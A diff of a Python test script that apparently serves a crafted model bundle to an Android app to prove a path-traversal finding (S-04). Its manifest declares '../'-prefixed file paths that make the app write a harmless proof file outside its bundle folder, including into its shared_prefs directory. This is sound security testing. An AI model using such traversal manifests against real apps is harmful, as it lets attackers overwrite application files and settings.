@@ -136,33 +136,58 @@ def cmd_check() -> int:
 
 # --------------------------------------------------------------------------- the sandbox server
 
+# A valid SpeciesModels document. downloadLocked() parses species.json BEFORE it fetches any
+# file, so a placeholder here aborts the download and no traversal is ever attempted. RAM on the
+# AVD is ~4 GB, so DevicePlanner.plan() falls past "gpu" (needs >=10) and "cpu" (needs >=6) and
+# selects "cpu-small".
+SPECIES = {"variants": [
+    {"id": i, "label": l, "model": f"species_{i}.tflite", "variant": i, "accelerator": a,
+     "min_ram_gb": r, "bytes": 1, "signature": "serving_default",
+     "input": {"name": "input", "dtype": "float32", "shape": [1, 3, 224, 224]},
+     "output": {"name": "output", "dtype": "float32", "shape": [1, 1024]},
+     "preprocess": {"mean": [0.481, 0.457, 0.408], "std": [0.268, 0.261, 0.275]}}
+    for i, l, a, r in (("gpu", "W8A16 (GPU)", "GPU", 10.0),
+                       ("cpu", "dynamic INT8 (CPU)", "CPU", 6.0),
+                       ("cpu-small", "INT4 (CPU, small)", "CPU", 0.0))
+]}
+
+
 def build_sandbox(root: Path, version: str) -> Path:
-    """A minimal bundle whose manifest carries two traversal entries and a low version."""
+    """A minimal bundle whose manifest carries three traversal entries and a low version."""
     vdir = root / version
     vdir.mkdir(parents=True)
+    files: list[dict] = []
 
-    payload = b'{"note": "S-04 proof: this file was written outside the bundle directory"}\n'
-    files = []
+    def record(declared_path: str, payload: bytes) -> None:
+        files.append({"path": declared_path, "bytes": len(payload),
+                      "sha256": hashlib.sha256(payload).hexdigest()})
 
-    def add(rel_on_disk: str, declared_path: str) -> None:
-        f = vdir / rel_on_disk
-        f.parent.mkdir(parents=True, exist_ok=True)
-        f.write_bytes(payload)
-        files.append({
-            "path": declared_path,
-            "bytes": len(payload),
-            "sha256": hashlib.sha256(payload).hexdigest(),
-        })
+    def add_plain(name: str, payload: bytes) -> None:
+        (vdir / name).write_bytes(payload)
+        record(name, payload)
 
-    # Legitimate-looking entries, so the download reaches the interesting ones.
-    for name in ("catalog.json", "species.json", "head.json", "detector.json"):
-        add(name, name)
+    def add_escape(declared_path: str, payload: bytes) -> None:
+        """The app requests vbase + declared_path. Whether the HTTP client collapses the '..'
+        segments before sending decides where the server looks, so write the payload at both
+        candidate locations and let the fetch succeed either way. Only the DECLARED path escapes
+        -- that is the finding: the app trusts `path` to choose its write location."""
+        record(declared_path, payload)
+        tail = "/".join(seg for seg in declared_path.split("/") if seg != "..")
+        for base in (root, vdir):
+            dst = base / tail
+            dst.parent.mkdir(parents=True, exist_ok=True)
+            dst.write_bytes(payload)
 
-    # The hostile entries. The payload is served from a harmless on-disk name; only the DECLARED
-    # path escapes, which is exactly the finding: the app trusts `path` for its write location.
-    add("escape_a", "../../../shared_prefs/S04_PROOF.xml")   # the real prefs
-    add("escape_b", "../../S04_PROOF_files_dir.json")        # filesDir/
-    add("escape_c", "../S04_PROOF_bundle_root.json")         # filesDir/bundle/
+    proof = b'{"note": "S-04 proof: written outside the bundle directory"}\n'
+
+    # species.json must deserialize; the rest are parsed only by load(), after the download.
+    add_plain("species.json", json.dumps(SPECIES).encode())
+    for name in ("catalog.json", "head.json", "detector.json"):
+        add_plain(name, proof)
+
+    add_escape("../../../shared_prefs/S04_PROOF.xml", proof)   # the real prefs
+    add_escape("../../S04_PROOF_files_dir.json", proof)        # filesDir/
+    add_escape("../S04_PROOF_bundle_root.json", proof)         # filesDir/bundle/
 
     manifest = {"version": version, "created": "2026-11-30T00:00:00+0000", "min_app": 0, "files": files}
     (vdir / "manifest.json").write_text(json.dumps(manifest, indent=0))
